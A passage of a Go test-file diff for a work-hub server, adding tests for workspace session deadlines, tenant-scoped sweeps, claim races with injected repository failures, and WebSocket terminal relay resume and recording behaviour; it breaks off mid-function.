@@ -1,6 +1,7 @@
 package hubserver
 
 import (
+	"context"
 	"database/sql"
 	"encoding/base64"
 	"encoding/json"
@@ -10,9 +11,7 @@ import (
 	"net/http/httptest"
 	"reflect"
 	"slices"
-	"strconv"
 	"strings"
-	"sync"
 	"sync/atomic"
 	"testing"
 	"time"
@@ -39,54 +38,618 @@ import (
 	"github.com/digitaldrywood/detent/internal/hubserver/runnerstore"
 	"github.com/digitaldrywood/detent/internal/hubserver/tenantstore"
 	"github.com/digitaldrywood/detent/internal/pgtransport"
-	"github.com/digitaldrywood/detent/internal/providercapacity"
 	"github.com/digitaldrywood/detent/internal/runnerauth"
-	"github.com/digitaldrywood/detent/internal/testenv"
 	"github.com/digitaldrywood/detent/internal/tracker"
 	"github.com/digitaldrywood/detent/internal/workspacesession"
 )
 
-// The relay is tested against real WebSocket connections on an httptest server
-// rather than by calling the handlers: the whole point of the relay protocol is what
-// happens between two sockets -- stream ownership, sequencing, acknowledgement,
-// supersession and resume -- and none of that is visible from a handler call.
+func (f workspaceFixture) read(t *testing.T, id string) workspacesession.Session {
+	t.Helper()
+	response := f.get(t, f.token, id)
+	requireNativeStatus(t, response, http.StatusOK)
+	var session workspacesession.Session
+	decodeHubResponse(t, response, &session)
+	return session
+}
 
-// relayFixture is a hub with workspace sessions enabled, one issue, one
-// enrolled runner that reports the read-only surfaces, and one bound workspace.
-type relayFixture struct {
-	nativeFixture
-	mu        sync.Mutex
-	clock     time.Time
-	server    *httptest.Server
-	runner    runnerFixture
-	workspace string
-	lease     tracker.NativeLease
-	item      string
-	// terminal turns the terminal surface on, in the configuration, in what
-	// the runner reports and in what the bind carries.
-	terminal bool
-	// exec turns the exec surface on the same way. It is off by default
-	// because exec is a surface a runner has to offer, exactly as the
-	// terminal is: a workspace whose runner never reported it must refuse the
-	// channel.
-	exec bool
-	// readOnly binds the workspace read-only, which is what a workspace on a
-	// still-running attempt is. It is the state that refuses exec whatever the
-	// runner can serve.
-	readOnly bool
-	// terminalDisabled reports the terminal capability from the runner while
-	// leaving workspaces.terminal.enabled off. It is the one shape that
-	// separates "this runner cannot serve a terminal" from "this organization
-	// has not turned terminals on", which are two different refusals a person
-	// has to be able to tell apart.
-	terminalDisabled bool
-	// noRecording turns workspaces.terminal.record off, which the terminal contract
-	// defaults to on.
-	noRecording bool
-	// git turns the git surface on the same way. It is off by default so the
-	// fixture keeps a workspace whose runner never reported the capability,
-	// which is what the channelPermitted refusal is tested against.
-	git bool
+func (f *workspaceRunnerFixture) setRequires(t *testing.T, id string, requires []string) {
+	t.Helper()
+	if _, err := hostedPostgresAdmin(t, f.service).ExecContext(t.Context(),
+		`UPDATE workspace_sessions SET requires = $4 WHERE organization_id=$1 AND project_id=$2 AND id = $3`, f.project.OrganizationID, f.project.ID, id, requires); err != nil {
+		t.Fatal(err)
+	}
+}
+
+// TestWorkspaceRequestWithNoRunnerFailsWithTheReasonOnTheResource walks the
+// no_runner deadline through the sweep and out to the reader.
+//
+// decideDeadline already has the timing as a table, but a person watching a
+// Files panel does not read decideDeadline: they read the resource, and the
+// surface turns its reason into the sentence that says why the wait ended. The
+// value of this test is the trip from the deadline to that field -- a
+// transition the sweep never applied, or applied without carrying the reason,
+// would leave the panel waiting on a state that never changes, which is the
+// defect this whole change is about.
+func TestWorkspaceRequestWithNoRunnerFailsWithTheReasonOnTheResource(t *testing.T) {
+	t.Parallel()
+	clock := &leaseTestClock{value: time.Now().UTC().Truncate(time.Microsecond)}
+	f := newWorkspaceFixture(t, &WorkspaceConfig{Enabled: true, RequestTimeout: time.Minute}, clock.Now)
+	opened := f.opened(t, f.token, map[string]any{
+		"work_item_id": string(f.issue.WorkItemID),
+		"requires":     []string{workspacesession.CapabilityFiles},
+	})
+	if opened.State != workspacesession.StateRequested {
+		t.Fatalf("a new workspace = %#v, want requested", opened)
+	}
+
+	clock.Advance(time.Minute)
+	f.service.workspaces.sweep(t.Context())
+
+	failed := f.read(t, opened.ID)
+	if failed.State != workspacesession.StateFailed || failed.Reason != workspacesession.ReasonNoRunner {
+		t.Fatalf("workspace after the request timeout = state %q reason %q, want failed no_runner", failed.State, failed.Reason)
+	}
+	if failed.RunnerID != "" {
+		t.Fatalf("a workspace no runner claimed reports runner %q", failed.RunnerID)
+	}
+}
+
+// Every deadline of the workspace session contract that no request would ever reach on its own.
+// decideDeadline is pure, so the whole timing contract is a table rather than
+// a set of tests that sleep.
+func TestWorkspaceLifecycleUsesConfiguredTenant(t *testing.T) {
+	t.Parallel()
+	base := newDefaultNativeFixture(t, Config{})
+	clock := &leaseTestClock{value: base.service.config.Clock().UTC().Truncate(time.Microsecond)}
+	fixtures := []nativeFixture{base, newNativeFixture(t, base.service, base.project.OrganizationID+"_second", "Second project")}
+	services := make([]*workspaceService, 0, 2)
+	for _, fixture := range fixtures {
+		subject := fixture.create(t, "lifecycle-subject")
+		server := &Service{config: Config{TenantRepository: base.service.config.TenantRepository, Hosted: &hostedplans.HostedConfig{OrganizationID: string(fixture.project.OrganizationID)}, Logger: discardLogger(), Clock: clock.Now}}
+		service := newWorkspaceService(server, WorkspaceConfig{Enabled: true})
+		if server.accessOrganization() != fixture.project.OrganizationID {
+			t.Fatalf("configured tenant resolved to %q", server.accessOrganization())
+		}
+		services = append(services, service)
+		for index := 1; index <= 2; index++ {
+			now := clock.Now()
+			if err := base.service.config.TenantRepository.WriteTenant(t.Context(), fixture.project.OrganizationID, corestore.Serving, func(w tenantstore.Writer) error {
+				_, err := w.(postgres.WorkspaceWriter).CreateWorkspaceSession(t.Context(), postgres.WorkspaceCreate{OrganizationID: fixture.project.OrganizationID, ProjectID: fixture.project.ID, ID: fmt.Sprintf("ws_%032x", index), SubjectWorkItemID: string(subject.WorkItemID), Requires: []string{"files"}, IdleTimeoutSeconds: 60, ExpiresAt: now.Add(time.Hour), RequestedExpiresAt: now.Add(time.Minute), CreatedBy: "example", CreatedAt: now})
+				return err
+			}); err != nil {
+				t.Fatal(err)
+			}
+		}
+	}
+	clock.Advance(time.Minute)
+	for selected, service := range services {
+		records, err := service.dueWorkspaces(t.Context(), clock.Now())
+		if err != nil {
+			t.Fatal(err)
+		}
+		if len(records) != 2 {
+			t.Fatalf("tenant %d sweep rows=%d", selected, len(records))
+		}
+		for _, record := range records {
+			if record.OrganizationID != fixtures[selected].project.OrganizationID {
+				t.Fatalf("sweep crossed tenant boundary: %+v", record)
+			}
+			moved, changed, err := service.applyDeadline(t.Context(), record, clock.Now())
+			if err != nil {
+				t.Fatal(err)
+			}
+			if !changed || moved.State != workspacesession.StateFailed || moved.Reason != workspacesession.ReasonNoRunner {
+				t.Fatalf("tenant deadline did not execute: changed=%t row=%+v", changed, moved)
+			}
+		}
+		for tenant, fixture := range fixtures {
+			if err := base.service.config.TenantRepository.ReadTenant(t.Context(), fixture.project.OrganizationID, corestore.Serving, func(r tenantstore.Reader) error {
+				rows, err := r.(postgres.WorkspaceReader).WorkspaceSessions(t.Context(), fixture.project.ID, "", 10)
+				if err != nil {
+					return err
+				}
+				if len(rows) != 2 {
+					t.Fatalf("tenant %d rows=%d", tenant, len(rows))
+				}
+				want := workspacesession.StateRequested
+				if tenant <= selected {
+					want = workspacesession.StateFailed
+				}
+				for _, row := range rows {
+					if row.State != want {
+						t.Fatalf("sweep %d mutated tenant %d: state=%q want=%q", selected, tenant, row.State, want)
+					}
+				}
+				return nil
+			}); err != nil {
+				t.Fatal(err)
+			}
+		}
+	}
+}
+
+type workspaceClaimChangeRepository struct {
+	tenantstore.Repository
+	before func()
+}
+
+func (r *workspaceClaimChangeRepository) WriteRunnerCommand(ctx context.Context, organization tracker.OrganizationID, credential, runner string, write func(context.Context, tenantstore.Writer) error) error {
+	if r.before != nil {
+		before := r.before
+		r.before = nil
+		before()
+	}
+	return r.Repository.(interface {
+		WriteRunnerCommand(context.Context, tracker.OrganizationID, string, string, func(context.Context, tenantstore.Writer) error) error
+	}).WriteRunnerCommand(ctx, organization, credential, runner, write)
+}
+
+func (r *workspaceClaimChangeRepository) ReadTenantSnapshot(ctx context.Context, organization tracker.OrganizationID, workload corestore.Workload, read func(tenantstore.Reader) error) error {
+	return r.Repository.(tenantstore.SnapshotRepository).ReadTenantSnapshot(ctx, organization, workload, read)
+}
+
+type workspaceClaimSourceFailureRepository struct {
+	*workspaceClaimChangeRepository
+	wrap func(tenantstore.Reader) tenantstore.Reader
+}
+
+func (r workspaceClaimSourceFailureRepository) ReadTenant(ctx context.Context, organization tracker.OrganizationID, workload corestore.Workload, read func(tenantstore.Reader) error) error {
+	return r.Repository.ReadTenant(ctx, organization, workload, func(reader tenantstore.Reader) error { return read(r.wrap(reader)) })
+}
+
+type workspaceClaimSourceFailureReader struct {
+	tenantstore.Reader
+	postgres.WorkspaceReader
+	source  string
+	attempt string
+	subject tracker.NativeWorkItemID
+	lease   string
+	failure error
+}
+
+func (r workspaceClaimSourceFailureReader) IsWorkspaceWorkItem(ctx context.Context, project tracker.ProjectID, item tracker.NativeWorkItemID) (bool, error) {
+	return r.Reader.IsWorkspaceWorkItem(ctx, project, item)
+}
+
+func (r workspaceClaimSourceFailureReader) Attempt(ctx context.Context, id string) (leasestore.Attempt, error) {
+	if r.source == "attempt" && id == r.attempt {
+		return leasestore.Attempt{}, r.failure
+	}
+	return r.Reader.Attempt(ctx, id)
+}
+
+func (r workspaceClaimSourceFailureReader) WorkItem(ctx context.Context, project tracker.ProjectID, id tracker.NativeWorkItemID) (corestore.WorkItem, error) {
+	if r.source == "subject" && id == r.subject {
+		return corestore.WorkItem{}, r.failure
+	}
+	return r.Reader.WorkItem(ctx, project, id)
+}
+
+func (r workspaceClaimSourceFailureReader) Lease(ctx context.Context, id string) (leasestore.Lease, error) {
+	if r.source == "lease" && id == r.lease {
+		return leasestore.Lease{}, r.failure
+	}
+	return r.Reader.Lease(ctx, id)
+}
+
+func (r workspaceClaimSourceFailureReader) RunnerForLease(ctx context.Context, id string) (runnerstore.Identity, error) {
+	if r.source == "attempt_runner" && id == r.lease {
+		return runnerstore.Identity{}, r.failure
+	}
+	return r.Reader.RunnerForLease(ctx, id)
+}
+
+func TestWorkspaceClaimableWhitebox(t *testing.T) {
+	t.Parallel()
+	surfaces := []string{workspacesession.CapabilityFiles, workspacesession.CapabilityDiff}
+	for _, test := range []struct {
+		name         string
+		requires     []string
+		capabilities workspacesession.Capabilities
+		retained     string
+	}{
+		{
+			name: "a changed capability report is rechecked at commit", requires: surfaces,
+			capabilities: workspacesession.Capabilities{Files: true},
+		},
+		{
+			name: "a changed retained attempt is rechecked at commit", requires: surfaces,
+			capabilities: workspaceTestCapabilities, retained: "runner_two",
+		},
+	} {
+		t.Run(test.name, func(t *testing.T) {
+			t.Parallel()
+			f := workspaceRunnerFixtureOn(t, newWorkspaceFixture(t, &WorkspaceConfig{Enabled: true, PersonMaxOpen: 50, PlanMaxOpen: 50, RetainAfterRun: defaultWorkspaceRetainAfterRun}))
+			admin := hostedPostgresAdmin(t, f.service)
+			heartbeat := func(capabilities workspacesession.Capabilities, isolation string) {
+				t.Helper()
+				requireNativeStatus(t, performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/machines/"+string(f.runner.binding.MachineID)+"/heartbeat", f.runner.redemption.Credential, map[string]any{
+					"display_name": "Runner", "capacity": 8, "version": minimumSupportedRunnerVersion, "backend_isolation": f.runner.redemption.BackendIsolation,
+					"workspace_capabilities": capabilities, "workspace_isolation": isolation,
+					"capacity_configuration": runnerauth.CapacityConfig{Revision: strings.Repeat("c", 64), LocalLimit: 8, ClientLimit: 8, RuntimeLimit: 8, Manageable: true, ObservedAt: f.service.config.Clock()},
+				}), http.StatusOK)
+			}
+			heartbeat(workspacesession.Capabilities{Files: true, Diff: true, Exec: true}, workspacesession.IsolationContainer)
+			session := f.opened(t, f.token, map[string]any{"work_item_id": string(f.issue.WorkItemID)})
+			item := f.item(t, session.ID)
+			f.setRequires(t, session.ID, test.requires)
+			isolation := workspacesession.IsolationContainer
+			heartbeat(workspaceTestCapabilities, isolation)
+			attempt := ""
+			if test.retained != "" {
+				owner := prepareRunner(t, f.nativeFixture, runnerauth.Read, runnerauth.Collaborate, runnerauth.Claim, runnerauth.Heartbeat, runnerauth.Events)
+				owner.enroll(t)
+				lease := nativeAttemptFixtureLease(t, owner, f.issue, hubapi.NewID("retained-session"))
+				start := nativeStartedEvent(lease)
+				start.IdempotencyKey = hubapi.NewID("start")
+				attempt = start.Data.AttemptID
+				requireNativeStatus(t, performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/work-items/"+string(f.issue.WorkItemID)+"/events", owner.redemption.Credential, start), http.StatusOK)
+			}
+			request := tracker.NativeClaim{PolicyID: f.policy, WorkItemID: tracker.NativeWorkItemID(item), MachineID: f.runner.binding.MachineID, SessionID: hubapi.NewID("workspace-claim"), TTLSeconds: 600, ProtocolMajor: 2, Capabilities: []string{"native_issues", "scoped_collaboration", tracker.NativeWorkspaceCapability}}
+			preview := performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/claims/preview", f.runner.redemption.Credential, tracker.NativeCapacityPreview{NativeClaim: request})
+			requireNativeStatus(t, preview, http.StatusOK)
+			var page tracker.NativeCapacityPage
+			decodeHubResponse(t, preview, &page)
+			if !slices.ContainsFunc(page.Items, func(value tracker.NativeIssue) bool { return value.WorkItemID == tracker.NativeWorkItemID(item) }) {
+				t.Fatal("workspace preview did not list candidate before race")
+			}
+			changed := false
+			original := f.service.config.TenantRepository
+			f.service.config.TenantRepository = &workspaceClaimChangeRepository{Repository: original, before: func() {
+				if attempt != "" {
+					if _, err := admin.ExecContext(t.Context(), "UPDATE workspace_sessions SET attempt_id=$4 WHERE organization_id=$1 AND project_id=$2 AND id=$3", f.project.OrganizationID, f.project.ID, session.ID, attempt); err != nil {
+						t.Fatal(err)
+					}
+				} else if err := original.WriteTenant(t.Context(), f.project.OrganizationID, corestore.Serving, func(w tenantstore.Writer) error {
+					return w.ReplaceRunnerWorkspaceReport(t.Context(), f.runner.binding.RunnerID, test.capabilities, isolation)
+				}); err != nil {
+					t.Fatal(err)
+				}
+				changed = true
+			}}
+			defer func() { f.service.config.TenantRepository = original }()
+			response := performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/claims", f.runner.redemption.Credential, request)
+			requireNativeStatus(t, response, http.StatusConflict)
+			if !changed {
+				t.Fatal("workspace claim did not reach the intervening write")
+			}
+			if err := f.service.config.TenantRepository.ReadTenant(t.Context(), f.project.OrganizationID, corestore.Serving, func(r tenantstore.Reader) error {
+				row, err := r.WorkItem(t.Context(), f.project.ID, tracker.NativeWorkItemID(item))
+				if err != nil {
+					return err
+				}
+				_, err = r.ActiveLeaseForIssue(t.Context(), row.ID)
+				if !errors.Is(err, corestore.ErrNotFound) {
+					t.Fatalf("refused workspace acquired a lease: %v", err)
+				}
+				return nil
+			}); err != nil {
+				t.Fatal(err)
+			}
+		})
+	}
+
+	for _, test := range []struct {
+		name, source string
+		failure      error
+		wantHealthy  bool
+	}{
+		{name: "missing attempt does not block the lane", source: "attempt", failure: corestore.ErrNotFound, wantHealthy: true},
+		{name: "missing subject does not block the lane", source: "subject", failure: corestore.ErrNotFound, wantHealthy: true},
+		{name: "missing lease does not block the lane", source: "lease", failure: corestore.ErrNotFound, wantHealthy: true},
+		{name: "missing retained runner does not block the lane", source: "attempt_runner", failure: corestore.ErrNotFound, wantHealthy: true},
+		{name: "backend failures remain errors", source: "attempt", failure: errors.New("example backend failure")},
+		{name: "authorization failures remain errors", source: "subject", failure: accessstore.ErrDenied},
+		{name: "tenant corruption remains an error", source: "attempt", failure: corestore.ErrTenantMismatch},
+		{name: "fence corruption remains an error", source: "lease", failure: corestore.ErrRevisionConflict},
+	} {
+		t.Run(test.name, func(t *testing.T) {
+			f := newWorkspaceRunnerFixture(t)
+			admin := hostedPostgresAdmin(t, f.service)
+			requireNativeStatus(t, performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/machines/"+string(f.runner.binding.MachineID)+"/heartbeat", f.runner.redemption.Credential, map[string]any{"display_name": "Runner", "capacity": 8, "version": minimumSupportedRunnerVersion, "backend_isolation": f.runner.redemption.BackendIsolation, "workspace_capabilities": workspacesession.Capabilities{Files: true, Diff: true, Exec: true}, "workspace_isolation": workspacesession.IsolationContainer, "capacity_configuration": runnerauth.CapacityConfig{Revision: strings.Repeat("c", 64), LocalLimit: 8, ClientLimit: 8, RuntimeLimit: 8, Manageable: true, ObservedAt: f.service.config.Clock()}}), http.StatusOK)
+			bad := f.opened(t, f.token, map[string]any{"work_item_id": string(f.issue.WorkItemID)})
+			other := f.create(t, "Healthy workspace subject")
+			good := f.opened(t, f.token, map[string]any{"work_item_id": string(other.WorkItemID)})
+			badItem, goodItem := f.item(t, bad.ID), f.item(t, good.ID)
+			lease := nativeAttemptFixtureLease(t, f.runner, f.issue, hubapi.NewID("source-session"))
+			start := nativeStartedEvent(lease)
+			start.IdempotencyKey = hubapi.NewID("source-start")
+			requireNativeStatus(t, performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/work-items/"+string(f.issue.WorkItemID)+"/events", f.runner.redemption.Credential, start), http.StatusOK)
+			attachedAttempt := start.Data.AttemptID
+			if test.wantHealthy && test.source == "attempt" {
+				attachedAttempt = hubapi.NewID("missing-attempt")
+			}
+			if test.wantHealthy && test.source == "attempt_runner" {
+				if _, err := admin.ExecContext(t.Context(), "DELETE FROM runner_lease_assignments WHERE organization_id=$1 AND lease_id=$2", f.project.OrganizationID, string(lease.ID)); err != nil {
+					t.Fatal(err)
+				}
+			}
+			if _, err := admin.ExecContext(t.Context(), "UPDATE workspace_sessions SET attempt_id=$4 WHERE organization_id=$1 AND project_id=$2 AND id=$3", f.project.OrganizationID, f.project.ID, bad.ID, attachedAttempt); err != nil {
+				t.Fatal(err)
+			}
+			original := f.service.config.TenantRepository
+			if err := original.WriteTenant(t.Context(), f.project.OrganizationID, corestore.Serving, func(w tenantstore.Writer) error {
+				for index, id := range []string{badItem, goodItem} {
+					entry, err := w.QueueEntry(t.Context(), f.project.ID, tracker.NativeWorkItemID(id), string(f.project.ID))
+					if err != nil {
+						return err
+					}
+					entry.Priority, entry.Rank = new(int64(0)), fmt.Sprintf("%04d", index)
+					if err := w.PutQueueEntry(t.Context(), entry); err != nil {
+						return err
+					}
+				}
+				return nil
+			}); err != nil {
+				t.Fatal(err)
+			}
+			failureSource := test.source
+			if test.wantHealthy && (test.source == "attempt" || test.source == "attempt_runner") {
+				failureSource = ""
+			}
+			f.service.config.TenantRepository = workspaceClaimSourceFailureRepository{workspaceClaimChangeRepository: &workspaceClaimChangeRepository{Repository: original}, wrap: func(r tenantstore.Reader) tenantstore.Reader {
+				return workspaceClaimSourceFailureReader{Reader: r, WorkspaceReader: r.(postgres.WorkspaceReader), source: failureSource, attempt: start.Data.AttemptID, subject: f.issue.WorkItemID, lease: string(lease.ID), failure: test.failure}
+			}}
+			defer func() { f.service.config.TenantRepository = original }()
+			credential, status, err := f.service.authenticateTenantAPIHash(t.Context(), f.project.OrganizationID, apikey.HashToken(f.runner.redemption.Credential), "", "")
+			if err != nil || status != http.StatusOK {
+				t.Fatalf("authenticate claim runner status=%d error=%v", status, err)
+			}
+			scope := hubscope.NativeScope{Organization: f.project.OrganizationID, Project: f.project.ID, Credential: credential}
+			if !test.wantHealthy {
+				err := f.service.config.TenantRepository.ReadTenant(t.Context(), scope.Organization, corestore.Serving, func(r tenantstore.Reader) error {
+					_, err := f.service.nativeWorkspaceClaimAllowed(t.Context(), r, scope, tracker.NativeWorkItemID(badItem), f.service.config.Clock())
+					return err
+				})
+				if !errors.Is(err, test.failure) {
+					t.Fatalf("workspace failure became a candidate refusal: %v want %v", err, test.failure)
+				}
+				return
+			}
+			request := tracker.NativeClaim{PolicyID: f.policy, MachineID: f.runner.binding.MachineID, SessionID: hubapi.NewID("lane"), TTLSeconds: 600, ProtocolMajor: 2, Capabilities: []string{"native_issues", "scoped_collaboration", tracker.NativeWorkspaceCapability}, LabelInclude: []string{workspaceItemLabel}}
+			preview := performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/claims/preview", f.runner.redemption.Credential, tracker.NativeCapacityPreview{NativeClaim: request, Limit: 100})
+			requireNativeStatus(t, preview, http.StatusOK)
+			var page tracker.NativeCapacityPage
+			decodeHubResponse(t, preview, &page)
+			if len(page.Items) != 1 || page.Items[0].WorkItemID != tracker.NativeWorkItemID(goodItem) {
+				t.Fatalf("one missing workspace source blocked preview: %+v", page)
+			}
+			response := performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/claims", f.runner.redemption.Credential, request)
+			requireNativeStatus(t, response, http.StatusOK)
+			var claimed tracker.NativeLease
+			decodeHubResponse(t, response, &claimed)
+			if claimed.WorkItemID != tracker.NativeWorkItemID(goodItem) {
+				t.Fatalf("workspace lane claimed=%s want=%s", claimed.WorkItemID, goodItem)
+			}
+			if err := original.ReadTenant(t.Context(), scope.Organization, corestore.Serving, func(r tenantstore.Reader) error {
+				cursor, err := r.SelectionCursor(t.Context(), f.runner.binding.RunnerID, scope.Project)
+				if err != nil {
+					return err
+				}
+				if cursor.Position.WorkItemID != tracker.NativeWorkItemID(badItem) {
+					t.Fatalf("skipped workspace did not advance selection: %+v", cursor)
+				}
+				row, err := r.WorkItem(t.Context(), scope.Project, tracker.NativeWorkItemID(badItem))
+				if err != nil {
+					return err
+				}
+				_, err = r.ActiveLeaseForIssue(t.Context(), row.ID)
+				if !errors.Is(err, corestore.ErrNotFound) {
+					t.Fatalf("unavailable workspace acquired lease: %v", err)
+				}
+				return nil
+			}); err != nil {
+				t.Fatal(err)
+			}
+		})
+	}
+
+}
+
+// terminalFrameOf builds one person-originated terminal frame.
+func terminalFrameOf(t *testing.T, kind, stream string, payload any) workspacesession.Frame {
+	t.Helper()
+	encoded, err := workspacesession.Encode(payload)
+	if err != nil {
+		t.Fatal(err)
+	}
+	return workspacesession.Frame{
+		Channel: workspacesession.ChannelTerminal, Stream: stream, Type: kind, Payload: encoded,
+	}
+}
+
+// terminalOutputFrame is a runner's output span, base64 as the terminal contract
+// requires: a PTY's bytes are text interleaved with escape sequences, and a
+// span cut at a frame boundary routinely ends inside one.
+func terminalOutputFrame(t *testing.T, stream, data string) workspacesession.Frame {
+	t.Helper()
+	return terminalFrameOf(t, workspacesession.TypeTerminalOutput, stream, workspacesession.TerminalOutput{
+		Data: base64.StdEncoding.EncodeToString([]byte(data)), Encoding: workspacesession.EncodingBase64,
+	})
+}
+
+// readTerminalRecordingsForTest reads the workspace's recordings, optionally
+// narrowed to one stream.
+func readTerminalRecordingsForTest(t *testing.T, f *relayFixture, stream string) []terminalRecordingRecord {
+	t.Helper()
+	credential, _, err := f.service.authenticateTenantAPIHash(t.Context(), f.project.OrganizationID, apikey.HashToken(f.token), "", "")
+	if err != nil {
+		t.Fatal(err)
+	}
+	scope := hubscope.NativeScope{Organization: f.project.OrganizationID, Project: f.project.ID, Credential: credential}
+	rows, err := f.service.readRecordings(t.Context(), scope, f.workspace, "", 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	matched := []terminalRecordingRecord{}
+	for _, row := range rows {
+		if stream != "" && row.StreamID != stream {
+			continue
+		}
+		recording, err := f.service.readRecording(t.Context(), scope, f.workspace, row.ID)
+		if err != nil {
+			t.Fatal(err)
+		}
+		matched = append(matched, recording)
+	}
+	return matched
+}
+
+// resumeFrame is a person's resume for one stream.
+func resumeFrame(t *testing.T, channel, stream string, lastSeq int64) workspacesession.Frame {
+	t.Helper()
+	payload, err := workspacesession.Encode(workspacesession.ResumePayload{Stream: stream, LastSeq: lastSeq})
+	if err != nil {
+		t.Fatal(err)
+	}
+	return workspacesession.Frame{Channel: channel, Type: workspacesession.TypeResume, Payload: payload}
+}
+
+// TestWorkspaceRelayResumesATerminalWithinTheWindow is the relay protocol's resume
+// applied to the one stream it was written for. A PTY survives its connection
+// dropping for sixty seconds, so a person who comes back inside the window
+// finds the same shell with the output they missed.
+func TestWorkspaceRelayResumesATerminalWithinTheWindow(t *testing.T) {
+	t.Parallel()
+	f := newRelayFixture(t, withTerminal)
+	runner := f.dialRunner(t)
+	person := f.dialPerson(t)
+
+	person.send(terminalOpenFrame())
+	stream := runner.receive().Stream
+	runner.send(terminalOutputFrame(t, stream, "before the drop"))
+	if answer := person.receive(); answer.Stream != stream {
+		t.Fatalf("output answered %+v", answer)
+	}
+	_ = person.socket.Close(websocket.StatusNormalClosure, "tab closed")
+	waitFor(t, func() bool { return f.service.workspaces.relay.detachedCount(f.workspace) == 1 })
+
+	// Inside the window the stream is parked rather than gone, and the runner
+	// was never told to close it: its PTY is still there.
+	f.advanceServing(t, workspacesession.ResumeWindow-time.Second)
+	resumed := f.dialPerson(t)
+	resumed.send(resumeFrame(t, workspacesession.ChannelTerminal, stream, 0))
+	answer := resumed.receive()
+	if answer.Type != workspacesession.TypeResumed || answer.Stream != stream {
+		t.Fatalf("resume answered %+v, want the same stream back", answer)
+	}
+	// The replay is what the person missed, which for a terminal is the screen
+	// they were looking at.
+	replayed := resumed.receive()
+	if replayed.Type != workspacesession.TypeTerminalOutput {
+		t.Fatalf("replay = %+v, want the missed output", replayed)
+	}
+	// And the shell is still writable: an input on the resumed stream reaches
+	// the same runner stream it did before.
+	resumed.send(terminalFrameOf(t, workspacesession.TypeTerminalInput, stream,
+		workspacesession.TerminalInput{Data: "still here\n"}))
+	forwarded := runner.receive()
+	if forwarded.Type != workspacesession.TypeTerminalInput || forwarded.Stream != stream {
+		t.Fatalf("input after a resume forwarded as %+v", forwarded)
+	}
+}
+
+// TestWorkspaceRelayLosesATerminalAfterTheWindow is the other half: past sixty
+// seconds the stream is swept, the runner is told to close it, and a resume is
+// refused. That close is what kills the PTY on the runner.
+func TestWorkspaceRelayLosesATerminalAfterTheWindow(t *testing.T) {
+	t.Parallel()
+	f := newRelayFixture(t, withTerminal)
+	runner := f.dialRunner(t)
+	person := f.dialPerson(t)
+
+	person.send(terminalOpenFrame())
+	stream := runner.receive().Stream
+	_ = person.socket.Close(websocket.StatusNormalClosure, "tab closed")
+	waitFor(t, func() bool { return f.service.workspaces.relay.detachedCount(f.workspace) == 1 })
+
+	f.advanceServing(t, workspacesession.ResumeWindow+time.Second)
+	f.service.workspaces.relay.sweep(t.Context(), f.at())
+
+	closed := runner.receive()
+	if closed.Type != workspacesession.TypeClose || closed.Stream != stream {
+		t.Fatalf("the sweep told the runner %+v, want a close on %q", closed, stream)
+	}
+	resumed := f.dialPerson(t)
+	resumed.send(resumeFrame(t, workspacesession.ChannelTerminal, stream, 0))
+	if payload := errorPayload(t, resumed.receive()); payload.Code != workspacesession.CodeResumeFailed {
+		t.Fatalf("a resume past the window answered %+v, want resume_failed", payload)
+	}
+}
+
+func TestWorkspaceRelayTerminalRecordingTeardownCorrection(t *testing.T) {
+	t.Parallel()
+	f := newRelayFixture(t, withTerminal)
+	runner := f.dialRunner(t)
+	person := f.dialPerson(t)
+	person.send(terminalOpenFrame())
+	stream := runner.receive().Stream
+	person.send(workspacesession.Frame{Channel: workspacesession.ChannelTerminal, Stream: stream, Type: workspacesession.TypeClose})
+	person.receive()
+	recordings := readTerminalRecordingsForTest(t, f, stream)
+	if len(recordings) != 1 {
+		t.Fatalf("recordings = %d, want 1", len(recordings))
+	}
+	recording := recordings[0]
+	t.Run("longer second teardown corrects the recording", func(t *testing.T) {
+		readUsage := func() int64 {
+			t.Helper()
+			var used int64
+			if err := f.service.accessRead(t.Context(), f.project.OrganizationID, func(reader tenantstore.Reader) error {
+				var err error
+				used, err = reader.CollaborationBytes(t.Context())
+				return err
+			}); err != nil {
+				t.Fatal(err)
+			}
+			return used
+		}
+		initialUsage := readUsage()
+		state := &terminalStreamState{ID: hubapi.NewID("termrec"), WorkspaceID: f.workspace, OrganizationID: string(f.project.OrganizationID), ProjectID: string(f.project.ID), RelaySessionID: recording.RelaySessionID, StreamID: recording.StreamID + "-correction", PrincipalID: recording.PrincipalID, Subject: recording.Subject, Isolation: recording.Isolation, SupportReason: recording.SupportReason, StartedAt: recording.StartedAt, Cols: recording.Cols, Rows: recording.Rows, Recording: workspacesession.NewRecording(recording.Cols, recording.Rows, recording.StartedAt)}
+		state.Recording.Append(workspacesession.AsciicastOutput, "first output", recording.StartedAt)
+		shorter := workspacesession.NewRecording(recording.Cols, recording.Rows, recording.StartedAt)
+		shorter.Append(workspacesession.AsciicastOutput, "first output", recording.StartedAt)
+		f.service.workspaces.finishTerminalRecording(t.Context(), state)
+		state.Recording.Append(workspacesession.AsciicastOutput, "second output", recording.StartedAt.Add(time.Microsecond))
+		f.service.workspaces.finishTerminalRecording(t.Context(), state)
+		corrected := readTerminalRecordingsForTest(t, f, state.StreamID)
+		if len(corrected) != 1 || corrected[0].Cast != state.Recording.Cast() || corrected[0].Bytes != int64(len(state.Recording.Cast())) || !strings.Contains(corrected[0].Cast, "second output") {
+			t.Fatalf("longer teardown was not retained: %+v", corrected)
+		}
+		beforeUsage := readUsage()
+		state.Recording = shorter
+		f.service.workspaces.finishTerminalRecording(t.Context(), state)
+		if used := readUsage(); used != beforeUsage {
+			t.Fatalf("discarded recording charged bytes: got=%d want=%d", used, beforeUsage)
+		}
+		again := readTerminalRecordingsForTest(t, f, state.StreamID)
+		if !reflect.DeepEqual(again, corrected) {
+			t.Fatalf("shorter teardown replaced complete recording: got=%+v want=%+v", again, corrected)
+		}
+		if err := f.service.accessRead(t.Context(), f.project.OrganizationID, func(reader tenantstore.Reader) error {
+			row, err := reader.(postgres.RelayActionReader).TerminalRecording(t.Context(), f.project.ID, state.ID)
+			if err != nil {
+				return err
+			}
+			used, err := reader.CollaborationBytes(t.Context())
+			if err != nil {
+				return err
+			}
